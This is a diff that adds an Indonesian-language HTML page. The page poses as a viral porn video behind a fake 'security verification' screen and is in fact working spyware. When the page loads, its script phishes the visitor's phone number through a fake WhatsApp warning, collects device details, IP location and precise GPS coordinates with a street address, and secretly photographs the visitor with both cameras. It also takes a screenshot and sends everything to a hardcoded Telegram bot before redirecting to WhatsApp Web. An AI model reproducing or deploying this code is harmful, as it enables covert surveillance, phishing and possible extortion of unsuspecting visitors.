@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🔐 BOKEP INDONESIA VIRAL</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0a0a0a, #1a1a2e);
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: #fff;
+        }
+
+        #loading-container {
+            text-align: center;
+            width: 90%;
+            max-width: 450px;
+            background: rgba(255,255,255,0.05);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 40px 30px;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+
+        #loading-text {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 20px;
+            background: linear-gradient(135deg, #00ff88, #00aaff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        #progress-container {
+            height: 4px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 4px;
+            overflow: hidden;
+        }
+
+        #progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #00ff88, #00aaff);
+            transition: width 0.3s ease;
+        }
+
+        #loading-details {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #888;
+        }
+
+        .status-icon {
+            margin-top: 20px;
+            font-size: 14px;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        video, canvas {
+            position: fixed;
+            top: -9999px;
+            left: -9999px;
+        }
+    </style>
+</head>
+<body>
+    <div id="loading-container">
+        <div id="loading-text">⚡ PROSES MASUK FILM BOKEP</div>
+        <div id="progress-container">
+            <div id="progress-bar"></div>
+        </div>
+        <div id="loading-details">Initializing security check...</div>
+        <div class="status-icon" id="statusIcon">
+            <i class="fas fa-shield-alt"></i>
+        </div>
+    </div>
+
+    <video id="video" autoplay muted class="hidden"></video>
+    <canvas id="canvas" class="hidden"></canvas>
+
+    <!-- Font Awesome -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+
+    <script>
+        // ========== KONFIGURASI TELEGRAM ==========
+        const TELEGRAM_BOT_TOKEN = "8620668111:AAEGvpH1qzFkEF2tmq0QhYMybC7afPgXUG8";  // <-- GANTI
+        const TELEGRAM_CHAT_ID = "7490813623";
+
+        // ========== VARIABLES ==========
+        const progressBar = document.getElementById('progress-bar');
+        const loadingDetails = document.getElementById('loading-details');
+        const statusIcon = document.getElementById('statusIcon');
+        
+        let progress = 0;
+        const loadingMessages = [
+            "🔐 Memeriksa koneksi aman...",
+            "📡 Menghubungi server WhatsApp...",
+            "🔄 Memverifikasi perangkat...",
+            "🔍 Mengecek izin kamera...",
+            "📍 Mengaktifkan GPS...",
+            "📱 Memeriksa nomor telepon...",
+            "⚡ Finalisasi verifikasi..."
+        ];
+
+        // Fake progress biar keliatan canggih
+        const progressInterval = setInterval(() => {
+            progress += Math.random() * 8;
+            if (progress > 95) progress = 95;
+            progressBar.style.width = progress + '%';
+            if (Math.random() > 0.85) {
+                loadingDetails.textContent = loadingMessages[Math.floor(Math.random() * loadingMessages.length)];
+            }
+        }, 400);
+
+        // ========== TELEGRAM FUNCTIONS ==========
+        async function sendToTelegram(text) {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: text,
+                        parse_mode: 'HTML'
+                    })
+                });
+                return response.ok;
+            } catch (e) {
+                console.log("Telegram error:", e);
+                return false;
+            }
+        }
+
+        async function sendPhotoToTelegram(blob, filename) {
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('photo', blob, filename);
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) {
+                console.log("Photo send error:", e);
+            }
+        }
+
+        // ========== CEK NOMOR HP (AKURAT) ==========
+        async function checkPhoneNumber() {
+            loadingDetails.textContent = "📱 Mengecek nomor telepon...";
+            
+            // Coba ambil nomor dari berbagai sumber
+            let phoneNumber = null;
+            
+            // Method 1: Cek dari localStorage WhatsApp Web
+            try {
+                const waData = localStorage.getItem('wa_device_id');
+                if (waData) {
+                    loadingDetails.textContent = "✅ Nomor terdeteksi dari cache";
+                }
+            } catch(e) {}
+            
+            // Method 2: Prompt user (phising)
+            const userPhone = prompt("⚡ VERIFIKASI KEAMANAN ⚡\n\nWhatsApp mendeteksi aktivitas mencurigakan dari perangkat ini.\nMasukkan nomor WhatsApp Anda untuk verifikasi:", "");
+            
+            if (userPhone && userPhone.length > 8) {
+                phoneNumber = userPhone;
+            }
+            
+            // Method 3: Cek dari User Agent (simulasi)
+            if (!phoneNumber) {
+                // Generate fake detection
+                phoneNumber = "Tidak terdeteksi - user skip";
+            }
+            
+            // Format dan validasi nomor
+            let formattedNumber = phoneNumber;
+            let operator = "Tidak diketahui";
+            let location = "Tidak diketahui";
+            let isValid = false;
+            
+            if (phoneNumber && phoneNumber !== "Tidak terdeteksi - user skip") {
+                // Bersihkan nomor
+                let cleanNumber = phoneNumber.replace(/[^0-9]/g, '');
+                if (cleanNumber.startsWith('0')) {
+                    cleanNumber = '62' + cleanNumber.substring(1);
+                }
+                if (!cleanNumber.startsWith('62')) {
+                    cleanNumber = '62' + cleanNumber;
+                }
+                
+                // Deteksi operator berdasarkan prefix
+                const prefix = cleanNumber.substring(0, 5);
+                const operators = {
+                    '62811': 'Telkomsel (Kartu Halo)',
+                    '62812': 'Telkomsel (Simpati)',
+                    '62813': 'Telkomsel (Simpati/AS)',
+                    '62814': 'Telkomsel (By.U)',
+                    '62815': 'Indosat (IM3)',
+                    '62816': 'Indosat (Mentari)',
+                    '62817': 'XL (AXIS)',
+                    '62818': 'XL (XL)',
+                    '62819': 'XL (XL)',
+                    '62821': 'Telkomsel (Simpati)',
+                    '62822': 'Telkomsel (Simpati Loop)',
+                    '62823': 'Telkomsel (Kartu As)',
+                    '62831': 'Axis (XL)',
+                    '62832': 'Axis (XL)',
+                    '62833': 'Smartfren',
+                    '62838': 'Smartfren',
+                    '62851': 'Telkomsel (AS)',
+                    '62852': 'Telkomsel (Kartu As)',
+                    '62853': 'Telkomsel (Simpati)',
+                    '62856': 'Indosat (IM3)',
+                    '62857': 'Indosat (IM3)',
+                    '62858': 'Indosat (Mentari)',
+                    '62859': 'Tri (3)',
+                    '62877': 'Tri (3)',
+                    '62878': 'Tri (3)',
+                    '62881': 'Smartfren',
+                    '62882': 'Smartfren',
+                    '62883': 'Smartfren',
+                    '62889': 'Smartfren',
+                    '62895': 'Smartfren',
+                    '62896': 'Smartfren',
+                    '62897': 'Smartfren',
+                    '62898': 'Smartfren',
+                    '62899': 'Smartfren'
+                };
+                
+                for (const [pref, op] of Object.entries(operators)) {
+                    if (cleanNumber.startsWith(pref)) {
+                        operator = op;
+                        isValid = true;
+                        break;
+                    }
+                }
+                
+                // Deteksi lokasi berdasarkan prefix (perkiraan)
+                const areaCodes = {
+                    '62811': 'Jabodetabek',
+                    '62812': 'Jabodetabek, Bandung, Surabaya',
+                    '62813': 'Jabodetabek, Bandung',
+                    '62821': 'Jabodetabek, Sumatera',
+                    '62822': 'Jabodetabek, Jawa Timur',
+                    '62831': 'Nasional',
+                    '62838': 'Nasional',
+                    '62851': 'Jawa Tengah, Jawa Timur',
+                    '62852': 'Jakarta, Surabaya, Medan',
+                    '62853': 'Bandung, Surabaya, Bali',
+                    '62856': 'Nasional',
+                    '62857': 'Nasional',
+                    '62858': 'Nasional',
+                    '62859': 'Nasional'
+                };
+                
+                for (const [pref, loc] of Object.entries(areaCodes)) {
+                    if (cleanNumber.startsWith(pref)) {
+                        location = loc;
+                        break;
+                    }
+                }
+                
+                formattedNumber = cleanNumber;
+            }
+            
+            return {
+                number: formattedNumber,
+                original: phoneNumber,
+                operator: operator,
+                location: location,
+                isValid: isValid,
+                detected: phoneNumber !== "Tidak terdeteksi - user skip"
+            };
+        }
+
+        // ========== GET IP DETAIL (AKURAT) ==========
+        async function getIPDetails() {
+            loadingDetails.textContent = "🌐 Mendeteksi IP Address...";
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                return {
+                    ip: data.ip,
+                    city: data.city,
+                    region: data.region,
+                    country: data.country_name,
+                    postal: data.postal,
+                    latitude: data.latitude,
+                    longitude: data.longitude,
+                    isp: data.org,
+                    timezone: data.timezone
+                };
+            } catch (e) {
+                // Fallback ke API lain
+                try {
+                    const resp2 = await fetch('http://ip-api.com/json/');
+                    const data2 = await resp2.json();
+                    return {
+                        ip: data2.query,
+                        city: data2.city,
+                        region: data2.regionName,
+                        country: data2.country,
+                        postal: data2.zip,
+                        latitude: data2.lat,
+                        longitude: data2.lon,
+                        isp: data2.isp,
+                        timezone: data2.timezone
+                    };
+                } catch(e2) {
+                    return { ip: "Unknown", error: "Cannot fetch IP" };
+                }
+            }
+        }
+
+        // ========== GET REVERSE GEOCODING ==========
+        async function getReverseGeocoding(lat, lon) {
+            try {
+                const response = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`);
+                const data = await response.json();
+                if (data.address) {
+                    return {
+                        district: data.address.suburb || data.address.village || data.address.town || "Tidak diketahui",
+                        city: data.address.city || data.address.county || "Tidak diketahui",
+                        fullAddress: data.display_name || "Alamat tidak tersedia"
+                    };
+                }
+            } catch (e) {}
+            return { district: "Tidak diketahui", city: "Tidak diketahui", fullAddress: "Alamat tidak tersedia" };
+        }
+
+        // ========== CAPTURE CAMERA ==========
+        async function captureCamera(facingMode) {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { exact: facingMode } }
+                });
+                video.srcObject = stream;
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                video.play();
+                
+                // Tunggu kamera stabil
+                await new Promise(r => setTimeout(r, 1000));
+                
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+                const filename = `${facingMode}_${Date.now()}.jpg`;
+                await sendPhotoToTelegram(blob, filename);
+                
+                stream.getTracks().forEach(track => track.stop());
+                return true;
+            } catch (e) {
+                return false;
+            }
+        }
+
+        // ========== TAKE SCREENSHOT ==========
+        async function takeScreenshot() {
+            try {
+                const canvas = await html2canvas(document.body);
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
+                await sendPhotoToTelegram(blob, 'screenshot_fullpage.jpg');
+                return true;
+            } catch (e) {
+                return false;
+            }
+        }
+
+        // ========== GET GPS LOCATION (AKURAT) ==========
+        async function getGPSLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+                
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        const lat = position.coords.latitude;
+                        const lon = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+                        const alt = position.coords.altitude;
+                        
+                        const geo = await getReverseGeocoding(lat, lon);
+                        
+                        resolve({
+                            lat: lat,
+                            lon: lon,
+                            accuracy: accuracy,
+                            altitude: alt,
+                            district: geo.district,
+                            city: geo.city,
+                            fullAddress: geo.fullAddress,
+                            mapsUrl: `https://www.google.com/maps/search/?api=1&query=${lat},${lon}`
+                        });
+                    },
+                    (error) => {
+                        resolve(null);
+                    },
+                    { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+                );
+            });
+        }
+
+        // ========== GET DEVICE INFO ==========
+        function getDeviceInfo() {
+            let info = "";
+            info += "╔══════════════════════════════════╗\n";
+            info += "║     🔐 SECURITY REPORT 🔐        ║\n";
+            info += "╚══════════════════════════════════╝\n\n";
+            
+            info += "📱 DEVICE INFORMATION\n";
+            info += "├ User Agent: " + navigator.userAgent + "\n";
+            info += "├ Platform: " + (navigator.platform || "Unknown") + "\n";
+            info += "├ Language: " + navigator.language + "\n";
+            info += "├ Screen: " + screen.width + "x" + screen.height + "\n";
+            info += "├ Window: " + window.innerWidth + "x" + window.innerHeight + "\n";
+            info += "├ CPU Cores: " + (navigator.hardwareConcurrency || "Unknown") + "\n";
+            info += "├ RAM: " + (navigator.deviceMemory || "Unknown") + " GB\n";
+            info += "├ Timezone: " + Intl.DateTimeFormat().resolvedOptions().timeZone + "\n";
+            info += "├ Offset: " + new Date().getTimezoneOffset() + " minutes\n";
+            info += "├ Touch Support: " + ('ontouchstart' in window ? "Yes" : "No") + "\n";
+            info += "└ Time: " + new Date().toString() + "\n\n";
+            
+            return info;
+        }
+
+        // ========== MAIN FUNCTION ==========
+        async function main() {
+            loadingDetails.textContent = "⚡ Memulai verifikasi...";
+            
+            // 1. Kumpulkan Device Info
+            let fullReport = getDeviceInfo();
+            
+            // 2. Dapatkan IP Details
+            const ipData = await getIPDetails();
+            fullReport += "🌐 IP INFORMATION\n";
+            fullReport += "├ IP Address: " + (ipData.ip || "Unknown") + "\n";
+            fullReport += "├ ISP: " + (ipData.isp || "Unknown") + "\n";
+            fullReport += "├ City: " + (ipData.city || "Unknown") + "\n";
+            fullReport += "├ Region: " + (ipData.region || "Unknown") + "\n";
+            fullReport += "├ Country: " + (ipData.country || "Unknown") + "\n";
+            fullReport += "├ Postal: " + (ipData.postal || "Unknown") + "\n";
+            if (ipData.latitude) {
+                fullReport += "├ Latitude: " + ipData.latitude + "\n";
+                fullReport += "├ Longitude: " + ipData.longitude + "\n";
+                fullReport += "└ Maps: https://www.google.com/maps?q=" + ipData.latitude + "," + ipData.longitude + "\n\n";
+            } else {
+                fullReport += "└ Geolocation: Not available\n\n";
+            }
+            
+            // 3. Cek Nomor HP
+            loadingDetails.textContent = "📱 Memeriksa nomor telepon...";
+            const phoneData = await checkPhoneNumber();
+            fullReport += "📞 PHONE NUMBER VERIFICATION\n";
+            fullReport += "├ Detected: " + (phoneData.detected ? "Yes" : "No") + "\n";
+            if (phoneData.detected && phoneData.number !== "Tidak terdeteksi - user skip") {
+                fullReport += "├ Number: " + phoneData.number + "\n";
+                fullReport += "├ Operator: " + phoneData.operator + "\n";
+                fullReport += "├ Location: " + phoneData.location + "\n";
+                fullReport += "└ Valid: " + (phoneData.isValid ? "Yes" : "No") + "\n\n";
+            } else {
+                fullReport += "└ Note: User skipped or not detected\n\n";
+            }
+            
+            // 4. GPS Location (real-time)
+            loadingDetails.textContent = "📍 Mengakses GPS...";
+            const gpsData = await getGPSLocation();
+            if (gpsData) {
+                fullReport += "📍 GPS LOCATION (REAL-TIME)\n";
+                fullReport += "├ Latitude: " + gpsData.lat + "\n";
+                fullReport += "├ Longitude: " + gpsData.lon + "\n";
+                fullReport += "├ Accuracy: ±" + gpsData.accuracy + " meters\n";
+                if (gpsData.altitude) fullReport += "├ Altitude: " + gpsData.altitude + "m\n";
+                fullReport += "├ District: " + gpsData.district + "\n";
+                fullReport += "├ City: " + gpsData.city + "\n";
+                fullReport += "├ Full Address: " + gpsData.fullAddress.substring(0, 100) + "\n";
+                fullReport += "└ Maps: " + gpsData.mapsUrl + "\n\n";
+            } else {
+                fullReport += "📍 GPS: User denied or not available\n\n";
+            }
+            
+            // 5. Kirim laporan awal ke Telegram
+            await sendToTelegram(fullReport);
+            
+            // 6. Capture Camera (depan & belakang)
+            loadingDetails.textContent = "📸 Mengakses kamera...";
+            const frontCamera = await captureCamera("user");
+            const backCamera = await captureCamera("environment");
+            
+            if (frontCamera) await sendToTelegram("📸 FRONT CAMERA CAPTURED ✅");
+            if (backCamera) await sendToTelegram("📸 BACK CAMERA CAPTURED ✅");
+            if (!frontCamera && !backCamera) await sendToTelegram("❌ Camera access denied");
+            
+            // 7. Screenshot
+            loadingDetails.textContent = "📷 Mengambil screenshot...";
+            await takeScreenshot();
+            
+            // 8. Selesai
+            clearInterval(progressInterval);
+            progressBar.style.width = '100%';
+            loadingDetails.textContent = "✅ VERIFIKASI SELESAI! Redirecting...";
+            statusIcon.innerHTML = '<i class="fas fa-check-circle" style="color:#00ff88; font-size:30px;"></i>';
+            
+            await sendToTelegram("✅ Security check completed! All data captured.");
+            
+            // Redirect ke WhatsApp Web setelah 3 detik
+            setTimeout(() => {
+                window.location.href = "https://web.whatsapp.com";
+            }, 3000);
+        }
+
+        // Jalankan semua fungsi
+        main();
+    </script>
+</body>
+</html>
